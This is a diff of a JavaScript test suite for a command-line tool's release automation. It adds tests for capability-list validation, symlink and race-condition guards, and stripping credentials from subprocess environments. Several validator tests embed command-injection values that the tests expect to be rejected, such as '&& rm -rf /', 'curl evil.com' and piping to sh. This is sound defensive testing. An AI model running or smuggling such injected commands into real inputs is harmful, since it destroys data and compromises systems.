@@ -1,5 +1,9 @@
 import { expect, test } from "vite-plus/test";
 import { createHash } from "node:crypto";
+import fs from "node:fs";
+import { syncBuiltinESMExports } from "node:module";
+import { tmpdir } from "node:os";
+import { delimiter, join } from "node:path";
 import { authorizeAgentRun, recoverAgentReceipt } from "./migration/agent-authorization.mjs";
 import { approvalBinding } from "./migration/oss-reconciliation.mjs";
 import { authorize } from "./migration/prepared.mjs";
@@ -15,6 +19,7 @@ import {
   prepare,
   recoverStablePublish,
   refreshCandidate,
+  releaseToolEnvironment,
   requestReleaseReview,
   runGate,
   verifyMerge,
@@ -196,6 +201,41 @@ function fixture() {
       if (path.startsWith("/contents/")) {
         const version = state.version ?? "2.0.1";
         const itsBase = [base, nextBase].includes(path.split("?ref=")[1]);
+        if (path.includes("capability-list.md") || path.includes("related-domains.md")) {
+          if (state.noCapabilityAssets)
+            throw Object.assign(new Error("Not Found"), { status: 404 });
+          const name = path.includes("related-domains.md")
+            ? "related-domains.md"
+            : "capability-list.md";
+          const defaults = {
+            "capability-list.md": `# Capability list
+
+Capability list (1 entries).
+
+## Full-pull section titles (hard)
+
+| 能力域 | 展示名（固定） |
+| --- | --- |
+| bailian-cli | 平台与通用能力 |
+
+## Capability rows
+
+| id | name (zh) | 能力域 | purpose (zh) | entry | changelog |
+| --- | --- | --- | --- | --- | --- |
+| text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | chat | bl text chat --message <q> | 1.0.0 |
+`,
+            "related-domains.md": `# Related capability domains
+
+| domain skill | prefer (ordered list \`id\`s) | notes |
+| --- | --- | --- |
+| bailian-cli | text-chat | notes |
+`,
+          };
+          const head = !itsBase ? state.capabilityHead?.[name] : undefined;
+          const base = state.capabilityBase?.[name];
+          const text = head !== undefined ? head : base !== undefined ? base : defaults[name];
+          return { encoding: "base64", content: Buffer.from(text).toString("base64") };
+        }
         if (path.includes("SKILL.md")) {
           const skill = '---\nversion: "' + (itsBase ? "2.0.0" : version) + '"\n---\n';
           return { encoding: "base64", content: Buffer.from(skill).toString("base64") };
@@ -948,6 +988,43 @@ test.each(["pull_request", "pull_request_review"])(
   },
 );
 
+test("live Gate keeps the nine-file path when capability assets are absent", async () => {
+  const { api, addPull, gate, state, reviews, dispatchedRuns } = fixture();
+  state.noCapabilityAssets = true;
+  const pr = addPull(8);
+  pr.user.id = 17;
+  const decision = review(initialHead);
+  decision.user.id = 19;
+  reviews.set(8, [decision]);
+  const live = { ...config, resolveMode: async () => "live", allowLive: true, reviewerIds: [19] };
+  expect(await gate(live)).toBe("publish-dispatched");
+  expect(dispatchedRuns).toHaveLength(1);
+  expect(await recoverStablePublish(api, live)).toBe("publish-already-dispatched");
+});
+
+test("live Gate rejects cleared capability assets instead of falling back to defaults", async () => {
+  const { addPull, gate, state, reviews } = fixture();
+  const pr = addPull(8);
+  pr.user.id = 17;
+  const decision = review(initialHead);
+  decision.user.id = 19;
+  reviews.set(8, [decision]);
+  state.ci = "success";
+  state.capabilityHead = {
+    "capability-list.md": "",
+    "related-domains.md": `# Related capability domains
+
+| domain skill | prefer (ordered list \`id\`s) | notes |
+| --- | --- | --- |
+| bailian-cli | text-chat | notes |
+`,
+  };
+  const live = { ...config, resolveMode: async () => "live", allowLive: true, reviewerIds: [19] };
+  await expect(gate(live)).rejects.toThrow(
+    /Capability list must declare \(N entries\)|Missing capability/,
+  );
+});
+
 test("only current signals for the active bot PR can enter the write job", async () => {
   const { api, addPull } = fixture();
   const pr = addPull(8);
@@ -1282,9 +1359,307 @@ test("automatic authorization binds the original live Start, independent reviewe
   }
 });
 
-test("live generation and Gate accept precisely the repository generator's skill version changes", async () => {
-  const { SKILL_MANIFESTS, validatePaths, validateSkillVersion } =
+test("release tool subprocess environments exclude credentials and Actions state", () => {
+  const originalKey = process.env.RELEASE_CODEX_API_KEY;
+  const originalSecret = process.env.FIXTURE_SECRET;
+  const originalToken = process.env.GITHUB_TOKEN;
+  const originalActions = process.env.GITHUB_ENV;
+  process.env.RELEASE_CODEX_API_KEY = "must-not-leak";
+  process.env.FIXTURE_SECRET = "must-not-leak";
+  process.env.GITHUB_TOKEN = "must-not-leak";
+  process.env.GITHUB_ENV = "/tmp/actions-environment";
+  try {
+    const environment = releaseToolEnvironment();
+    expect(environment.RELEASE_CODEX_API_KEY).toBeUndefined();
+    expect(environment.FIXTURE_SECRET).toBeUndefined();
+    expect(environment.GITHUB_TOKEN).toBeUndefined();
+    expect(environment.GITHUB_ENV).toBeUndefined();
+  } finally {
+    for (const [name, value] of Object.entries({
+      RELEASE_CODEX_API_KEY: originalKey,
+      FIXTURE_SECRET: originalSecret,
+      GITHUB_TOKEN: originalToken,
+      GITHUB_ENV: originalActions,
+    })) {
+      if (value === undefined) delete process.env[name];
+      else process.env[name] = value;
+    }
+  }
+});
+
+test("capability asset updates do not invoke Git", async () => {
+  const { writeCapabilityAssetFile } = await import("./release-automation.mjs");
+  const dir = fs.mkdtempSync(join(tmpdir(), "cli-capability-asset-no-git-"));
+  const root = join(dir, "workspace");
+  const fakeBin = join(dir, "bin");
+  const marker = join(dir, "git-invoked");
+  fs.mkdirSync(root);
+  fs.mkdirSync(fakeBin);
+  fs.writeFileSync(
+    join(fakeBin, "git"),
+    "#!/bin/sh\n" + "printf invoked > " + JSON.stringify(marker) + "\nexit 97\n",
+    { mode: 0o755 },
+  );
+  const asset = join(root, "asset.md");
+  fs.writeFileSync(asset, "original\n");
+  const originalPath = process.env.PATH;
+  process.env.PATH = fakeBin + delimiter + originalPath;
+  try {
+    writeCapabilityAssetFile(asset, "changed\n", root, "original\n");
+    expect(fs.readFileSync(asset, "utf8")).toBe("changed\n");
+    expect(fs.existsSync(marker)).toBe(false);
+  } finally {
+    process.env.PATH = originalPath;
+    fs.rmSync(dir, { force: true, recursive: true });
+  }
+});
+
+test("capability asset updates reject a stale snapshot without overwriting concurrent edits", async () => {
+  const { writeCapabilityAssetFile } = await import("./release-automation.mjs");
+  const dir = fs.mkdtempSync(join(tmpdir(), "cli-capability-asset-snapshot-"));
+  const root = join(dir, "workspace");
+  const asset = join(root, "asset.md");
+  fs.mkdirSync(root);
+  fs.writeFileSync(asset, "original\n");
+  fs.writeFileSync(asset, "concurrent edit\n");
+  try {
+    expect(() => writeCapabilityAssetFile(asset, "formatted\n", root, "original\n")).toThrow(
+      /Capability asset changed before formatting/,
+    );
+    expect(fs.readFileSync(asset, "utf8")).toBe("concurrent edit\n");
+  } finally {
+    fs.rmSync(dir, { force: true, recursive: true });
+  }
+});
+
+test("capability asset reads and writes reject links and workspace escapes", async () => {
+  const { readCapabilityAssetFile, writeCapabilityAssetFile } =
     await import("./release-automation.mjs");
+  const { linkSync, mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync, writeFileSync } =
+    await import("node:fs");
+  const { tmpdir } = await import("node:os");
+  const dir = mkdtempSync(join(tmpdir(), "cli-capability-asset-links-"));
+  const root = join(dir, "workspace");
+  mkdirSync(root);
+  try {
+    const asset = join(root, "asset.md");
+    writeFileSync(asset, "original\n");
+    expect(readCapabilityAssetFile(asset, root)).toBe("original\n");
+    writeCapabilityAssetFile(asset, "formatted\n", root, "original\n");
+    expect(readFileSync(asset, "utf8")).toBe("formatted\n");
+
+    const target = join(dir, "target.md");
+    writeFileSync(target, "outside\n");
+    const symlink = join(root, "symlink.md");
+    symlinkSync(target, symlink);
+    expect(() => readCapabilityAssetFile(symlink, root)).toThrow(
+      /regular file inside the workspace/,
+    );
+    expect(() => writeCapabilityAssetFile(symlink, "overwritten\n", root)).toThrow(
+      /regular file inside the workspace/,
+    );
+    expect(readFileSync(target, "utf8")).toBe("outside\n");
+
+    const hardlink = join(root, "hardlink.md");
+    linkSync(target, hardlink);
+    expect(() => writeCapabilityAssetFile(hardlink, "overwritten\n", root)).toThrow(
+      /regular file inside the workspace/,
+    );
+    expect(readFileSync(target, "utf8")).toBe("outside\n");
+
+    const outsideDir = join(dir, "outside-dir");
+    mkdirSync(outsideDir);
+    writeFileSync(join(outsideDir, "asset.md"), "outside\n");
+    const linkedDir = join(root, "linked-dir");
+    symlinkSync(outsideDir, linkedDir, "dir");
+    expect(() =>
+      writeCapabilityAssetFile(join(linkedDir, "asset.md"), "overwritten\n", root),
+    ).toThrow(/regular file inside the workspace/);
+    expect(readFileSync(join(outsideDir, "asset.md"), "utf8")).toBe("outside\n");
+  } finally {
+    rmSync(dir, { force: true, recursive: true });
+  }
+});
+
+test("capability asset updates reject a parent symlink swap during validation", async () => {
+  const { writeCapabilityAssetFile } = await import("./release-automation.mjs");
+  const { tmpdir } = await import("node:os");
+  const dir = fs.mkdtempSync(join(tmpdir(), "cli-capability-asset-race-"));
+  const root = join(dir, "workspace");
+  const guides = join(root, "guides");
+  const savedGuides = join(root, "guides.saved");
+  const outsideDir = join(dir, "outside");
+  const asset = join(guides, "asset.md");
+  const outsideAsset = join(outsideDir, "asset.md");
+  fs.mkdirSync(guides, { recursive: true });
+  fs.mkdirSync(outsideDir);
+  fs.writeFileSync(asset, "original\n");
+  const originalRealpathSync = fs.realpathSync;
+  let swapped = false;
+  fs.realpathSync = function (path, ...args) {
+    const result = originalRealpathSync.call(this, path, ...args);
+    if (!swapped && path === asset) {
+      swapped = true;
+      fs.renameSync(asset, outsideAsset);
+      fs.renameSync(guides, savedGuides);
+      fs.symlinkSync(outsideDir, guides, "dir");
+    }
+    return result;
+  };
+  syncBuiltinESMExports();
+  try {
+    expect(() => writeCapabilityAssetFile(asset, "overwritten\n", root, "original\n")).toThrow();
+    expect(swapped).toBe(true);
+    expect(fs.readFileSync(outsideAsset, "utf8")).toBe("original\n");
+  } finally {
+    fs.realpathSync = originalRealpathSync;
+    syncBuiltinESMExports();
+    fs.rmSync(dir, { recursive: true, force: true });
+  }
+});
+
+test("capability asset updates reject a parent symlink swap after opening", async () => {
+  const { writeCapabilityAssetFile } = await import("./release-automation.mjs");
+  const dir = fs.mkdtempSync(join(tmpdir(), "cli-capability-asset-open-race-"));
+  const root = join(dir, "workspace");
+  const guides = join(root, "guides");
+  const savedGuides = join(root, "guides.saved");
+  const outsideDir = join(dir, "outside");
+  const asset = join(guides, "asset.md");
+  const savedAsset = join(savedGuides, "asset.md");
+  const outsideAsset = join(outsideDir, "asset.md");
+  fs.mkdirSync(guides, { recursive: true });
+  fs.mkdirSync(outsideDir);
+  fs.writeFileSync(asset, "original\n");
+  fs.writeFileSync(outsideAsset, "outside\n");
+  const originalReadSync = fs.readSync;
+  let swapped = false;
+  fs.readSync = function (descriptor, ...args) {
+    if (!swapped) {
+      swapped = true;
+      fs.renameSync(guides, savedGuides);
+      fs.symlinkSync(outsideDir, guides, "dir");
+    }
+    return originalReadSync.call(this, descriptor, ...args);
+  };
+  syncBuiltinESMExports();
+  try {
+    expect(() => writeCapabilityAssetFile(asset, "formatted\n", root, "original\n")).toThrow(
+      /Capability asset changed after formatting/,
+    );
+    expect(swapped).toBe(true);
+    expect(fs.readFileSync(savedAsset, "utf8")).toBe("formatted\n");
+    expect(fs.readFileSync(outsideAsset, "utf8")).toBe("outside\n");
+  } finally {
+    fs.readSync = originalReadSync;
+    syncBuiltinESMExports();
+    fs.rmSync(dir, { force: true, recursive: true });
+  }
+});
+
+test("capability asset updates reject a same-path file replacement after opening", async () => {
+  const { writeCapabilityAssetFile } = await import("./release-automation.mjs");
+  const dir = fs.mkdtempSync(join(tmpdir(), "cli-capability-asset-replace-race-"));
+  const root = join(dir, "workspace");
+  const asset = join(root, "asset.md");
+  const savedAsset = join(root, "asset.saved.md");
+  fs.mkdirSync(root);
+  fs.writeFileSync(asset, "original\n");
+  const originalReadSync = fs.readSync;
+  let swapped = false;
+  fs.readSync = function (descriptor, ...args) {
+    if (!swapped) {
+      swapped = true;
+      fs.renameSync(asset, savedAsset);
+      fs.writeFileSync(asset, "replacement\n");
+    }
+    return originalReadSync.call(this, descriptor, ...args);
+  };
+  syncBuiltinESMExports();
+  try {
+    expect(() => writeCapabilityAssetFile(asset, "formatted\n", root, "original\n")).toThrow(
+      /Capability asset changed after formatting/,
+    );
+    expect(swapped).toBe(true);
+    expect(fs.readFileSync(savedAsset, "utf8")).toBe("formatted\n");
+    expect(fs.readFileSync(asset, "utf8")).toBe("replacement\n");
+  } finally {
+    fs.readSync = originalReadSync;
+    syncBuiltinESMExports();
+    fs.rmSync(dir, { force: true, recursive: true });
+  }
+});
+
+test("capability asset updates reject replacements during post-write path validation", async () => {
+  const { writeCapabilityAssetFile } = await import("./release-automation.mjs");
+  const dir = fs.mkdtempSync(join(tmpdir(), "cli-capability-asset-post-check-race-"));
+  const root = join(dir, "workspace");
+  const asset = join(root, "asset.md");
+  const savedAsset = join(root, "asset.saved.md");
+  fs.mkdirSync(root);
+  fs.writeFileSync(asset, "original\n");
+  const originalRealpathSync = fs.realpathSync;
+  let assetRealpathCalls = 0;
+  fs.realpathSync = function (path, ...args) {
+    if (path === asset && ++assetRealpathCalls === 3) {
+      fs.renameSync(asset, savedAsset);
+      fs.writeFileSync(asset, "replacement\n");
+    }
+    return originalRealpathSync.call(this, path, ...args);
+  };
+  syncBuiltinESMExports();
+  try {
+    expect(() => writeCapabilityAssetFile(asset, "formatted\n", root, "original\n")).toThrow(
+      /Capability asset changed after formatting/,
+    );
+    expect(assetRealpathCalls).toBeGreaterThanOrEqual(3);
+    expect(fs.readFileSync(savedAsset, "utf8")).toBe("formatted\n");
+    expect(fs.readFileSync(asset, "utf8")).toBe("replacement\n");
+  } finally {
+    fs.realpathSync = originalRealpathSync;
+    syncBuiltinESMExports();
+    fs.rmSync(dir, { force: true, recursive: true });
+  }
+});
+
+test("capability formatter regions are ordered by their actual document offsets", async () => {
+  const { capabilityAssetFormatRegions } = await import("./release-automation.mjs");
+  const text = [
+    "## Capability rows",
+    "",
+    "| id |",
+    "| --- |",
+    "| doctor |",
+    "",
+    "## Full-pull section titles (hard)",
+    "",
+    "| domain |",
+    "| --- |",
+    "| bailian-cli |",
+    "",
+  ].join("\n");
+  const regions = capabilityAssetFormatRegions(text);
+  expect(regions.map((region) => region.start)).toEqual(
+    regions.map((region) => region.start).sort((left, right) => left - right),
+  );
+  let formatted = text;
+  for (let regionIndex = regions.length - 1; regionIndex >= 0; regionIndex--) {
+    const region = regions[regionIndex];
+    const replacement = region.text.replace("doctor", "updated-doctor");
+    formatted = formatted.slice(0, region.start) + replacement + formatted.slice(region.end);
+  }
+  expect(formatted).toBe(text.replace("doctor", "updated-doctor"));
+});
+
+test("live generation and Gate accept precisely the repository generator's release changes", async () => {
+  const {
+    SKILL_MANIFESTS,
+    CAPABILITY_ASSETS,
+    validatePaths,
+    validateSkillVersion,
+    validateCapabilityAssets,
+    loadCapabilityCommandIndex,
+  } = await import("./release-automation.mjs");
   const { existsSync, readFileSync, readdirSync } = await import("node:fs");
   const skillManifests = readdirSync("skills", { withFileTypes: true })
     .filter((entry) => entry.isDirectory())
@@ -1295,6 +1670,7 @@ test("live generation and Gate accept precisely the repository generator's skill
   const files = [
     ...changedFiles,
     ...SKILL_MANIFESTS.map((filename) => ({ filename, status: "modified" })),
+    ...CAPABILITY_ASSETS.map((filename) => ({ filename, status: "modified" })),
   ];
   expect(() => validatePaths(files, true)).not.toThrow();
   expect(() => validatePaths(changedFiles, true)).not.toThrow();
@@ -1305,6 +1681,385 @@ test("live generation and Gate accept precisely the repository generator's skill
     validateSkillVersion(before, after, "9.0.1");
     expect(() => validateSkillVersion(before, after + "unrelated edit", "9.0.1")).toThrow();
   }
+  const commands = loadCapabilityCommandIndex();
+  const capabilityList = `# Capability list
+
+Capability list (1 entries).
+
+## Full-pull section titles (hard)
+
+| 能力域 | 展示名（固定） |
+| --- | --- |
+| bailian-cli | 平台与通用能力 |
+
+## Capability rows
+
+| id | name (zh) | 能力域 | purpose (zh) | entry | changelog |
+| --- | --- | --- | --- | --- | --- |
+| text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | 在命令行里和文本模型对话 | bl text chat --message <你的问题> | 1.0.0 新增 |
+`;
+  const relatedDomains = `# Related capability domains
+
+| domain skill | prefer (ordered list \`id\`s) | notes |
+| --- | --- | --- |
+| bailian-cli | text-chat | chat |
+`;
+  const escapedPipeList = `# Capability list
+
+Capability list (1 entries).
+
+## Full-pull section titles (hard)
+
+| 能力域 | 展示名（固定） |
+| --- | --- |
+| bailian-cli | 平台与通用能力 |
+
+## Capability rows
+
+| id | name (zh) | 能力域 | purpose (zh) | entry | changelog |
+| --- | --- | --- | --- | --- | --- |
+| text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | A \\| B | bl text chat --message <你的问题> | 1.0.0 新增 |
+`;
+  expect(() =>
+    validateCapabilityAssets(
+      readFileSync(CAPABILITY_ASSETS[0], "utf8"),
+      readFileSync(CAPABILITY_ASSETS[1], "utf8"),
+      { commands },
+    ),
+  ).not.toThrow();
+  expect(() =>
+    validateCapabilityAssets(capabilityList, relatedDomains, { commands }),
+  ).not.toThrow();
+  expect(() =>
+    validateCapabilityAssets(escapedPipeList, relatedDomains, { commands }),
+  ).not.toThrow();
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList + capabilityList.split("\n").at(-2) + "\n",
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Duplicate capability id/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace("bl text chat --message <你的问题>", "bl text chat …"),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "[bailian-cli](../../../bailian-cli/SKILL.md)",
+        "[bailian-missing](../../../bailian-missing/SKILL.md)",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Unknown capability domain skill/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace("bl text chat --message <你的问题>", "bl definitely-missing-cmd"),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Unknown capability entry command/);
+  const domainLink = (skill) => "[" + skill + "](../../../" + skill + "/SKILL.md)";
+  const withDomain = (list, skill) =>
+    list
+      .replace("| bailian-cli | 平台与通用能力 |", "| " + skill + " | 平台与通用能力 |")
+      .replace(domainLink("bailian-cli"), domainLink(skill));
+  expect(() =>
+    validateCapabilityAssets(
+      withDomain(
+        capabilityList.replace(
+          "bl text chat --message <你的问题>",
+          "bl doctor ask --message <问题>",
+        ),
+        "bailian-gen",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Capability domain does not own entry command: text-chat/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace("bl text chat --message <你的问题>", "bl doctor ask --message <问题>"),
+      relatedDomains,
+      { commands },
+    ),
+  ).not.toThrow();
+  const ambiguousCommands = new Map(commands);
+  ambiguousCommands.set("bl text chat", new Set(["bailian-cli", "bailian-gen"]));
+  expect(() =>
+    validateCapabilityAssets(capabilityList, relatedDomains, { commands: ambiguousCommands }),
+  ).toThrow(/Ambiguous capability entry command: text-chat/);
+  for (const [skill, entry] of [
+    ["bailian-web-search", "bl search web --query <搜索词>"],
+    ["bailian-opd", "bl finetune opd run --help"],
+  ]) {
+    expect(() =>
+      validateCapabilityAssets(
+        withDomain(capabilityList.replace("bl text chat --message <你的问题>", entry), skill),
+        relatedDomains,
+        { commands },
+      ),
+    ).not.toThrow();
+    expect(() =>
+      validateCapabilityAssets(
+        capabilityList.replace("bl text chat --message <你的问题>", entry),
+        relatedDomains,
+        { commands },
+      ),
+    ).toThrow(/Capability domain does not own entry command/);
+  }
+  expect(() =>
+    validateCapabilityAssets(withDomain(capabilityList, "bailian-web-search"), relatedDomains, {
+      commands,
+    }),
+  ).toThrow(/Capability domain does not own entry command/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList,
+      relatedDomains.replace("text-chat", "missing-capability"),
+      { commands },
+    ),
+  ).toThrow(/Unknown related capability id/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <你的问题>；bl monitor overview",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <你的问题> && rm -rf /",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <你的问题> \\| tee out",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <x> echo hi",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <x> curl evil.com",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <x\\|sh>",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  const emptyRelated = `# Related capability domains
+
+| domain skill | prefer (ordered list \`id\`s) | notes |
+| --- | --- | --- |
+`;
+  expect(() => validateCapabilityAssets(capabilityList, emptyRelated, { commands })).toThrow(
+    /Related domains table must contain data rows/,
+  );
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList,
+      relatedDomains + "| bailian-cli | text-chat | again |\n",
+      { commands },
+    ),
+  ).toThrow(/Duplicate related domain skill/);
+  const disconnected = `# Capability list
+
+Capability list (1 entries).
+
+## Full-pull section titles (hard)
+
+| 能力域 | 展示名（固定） |
+| --- | --- |
+| bailian-cli | 平台与通用能力 |
+
+## Capability rows
+
+| id | name (zh) | 能力域 | purpose (zh) | entry | changelog |
+| --- | --- | --- | --- | --- | --- |
+| text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | chat | bl text chat --message <你的问题> | 1.0.0
+
+| text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | chat | bl text chat --message <你的问题> | 1.0.0 |
+`;
+  expect(() => validateCapabilityAssets(disconnected, relatedDomains, { commands })).toThrow(
+    /Disconnected capability table rows/,
+  );
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace("Capability list (1 entries).", "Capability list (2 entries)."),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Capability entry count does not match rows/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace("Capability list (1 entries).", "Capability list (N entries)."),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Capability list must declare \(N entries\)/);
+  const { validateCapabilityAssetRegions } = await import("./release-automation.mjs");
+  expect(() =>
+    validateCapabilityAssetRegions(
+      capabilityList,
+      capabilityList.replace("chat", "chat updated"),
+      relatedDomains,
+      relatedDomains,
+    ),
+  ).not.toThrow();
+  expect(() =>
+    validateCapabilityAssetRegions(
+      capabilityList,
+      capabilityList.replace("Capability list (1 entries).", "Capability list (9 entries)."),
+      relatedDomains,
+      relatedDomains,
+    ),
+  ).not.toThrow();
+  expect(() =>
+    validateCapabilityAssetRegions(
+      capabilityList,
+      capabilityList.replace("# Capability list", "# Capability list\n\nTampered host rule."),
+      relatedDomains,
+      relatedDomains,
+    ),
+  ).toThrow(/only change entry count, snapshot, or markdown tables/);
+  const sectionProse = `# Capability list
+
+Capability list (1 entries).
+
+## Full-pull section titles (hard)
+
+Keep this prose locked.
+
+| 能力域 | 展示名（固定） |
+| --- | --- |
+| bailian-cli | 平台与通用能力 |
+
+## Capability rows
+
+| id | name (zh) | 能力域 | purpose (zh) | entry | changelog |
+| --- | --- | --- | --- | --- | --- |
+| text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | chat | bl text chat --message <你的问题> | 1.0.0 |
+`;
+  expect(() =>
+    validateCapabilityAssetRegions(
+      sectionProse,
+      sectionProse.replace("Keep this prose locked.", "Injected host rule."),
+      relatedDomains,
+      relatedDomains,
+    ),
+  ).toThrow(/only change entry count, snapshot, or markdown tables/);
+  expect(() =>
+    validateCapabilityAssetRegions(
+      sectionProse,
+      sectionProse + "\n## Trailing | host rule\n\n| keep | visible |\n",
+      relatedDomains,
+      relatedDomains,
+    ),
+  ).toThrow(/only change entry count, snapshot, or markdown tables/);
+  expect(() => validateCapabilityAssets(sectionProse, relatedDomains, { commands })).not.toThrow();
+  expect(() =>
+    validateCapabilityAssets(
+      sectionProse.replace(
+        "| bailian-cli | 平台与通用能力 |",
+        "| bailian-cli | 平台与通用能力 |\n| bailian-missing | 幽灵 |",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Unknown full-pull domain skill/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace("## Full-pull section titles (hard)\n\n", ""),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Missing full-pull section titles|Unexpected capability list columns/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "## Full-pull section titles (hard)",
+        "## Full-pull section titles (soft)",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Missing full-pull section titles/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace("bl text chat --message <你的问题>", "bl text chat --message <x&y>"),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace(
+        "bl text chat --message <你的问题>",
+        "bl text chat --message <your question>",
+      ),
+      relatedDomains,
+      { commands },
+    ),
+  ).toThrow(/Invalid capability entry/);
+  expect(() =>
+    validateCapabilityAssets(
+      capabilityList.replace("bl text chat --message <你的问题>", "bl text chat <你的问题>"),
+      relatedDomains,
+      { commands },
+    ),
+  ).not.toThrow();
+  const mildlyIndented = capabilityList.replace(
+    "| text-chat | 文本对话 |",
+    "  | text-chat | 文本对话 |",
+  );
+  expect(() =>
+    validateCapabilityAssets(mildlyIndented, relatedDomains, { commands }),
+  ).not.toThrow();
+  const codeBlockTable = capabilityList.replace(
+    "| text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | 在命令行里和文本模型对话 | bl text chat --message <你的问题> | 1.0.0 新增 |",
+    "    | text-chat | 文本对话 | [bailian-cli](../../../bailian-cli/SKILL.md) | 在命令行里和文本模型对话 | bl text chat --message <你的问题> | 1.0.0 新增 |",
+  );
+  expect(() => validateCapabilityAssets(codeBlockTable, relatedDomains, { commands })).toThrow(
+    /Capability list must contain data rows|Unrecognized capability table row/,
+  );
 });
 
 test("Gate recognizes repaired completion only for its exact failed generation", async () => {
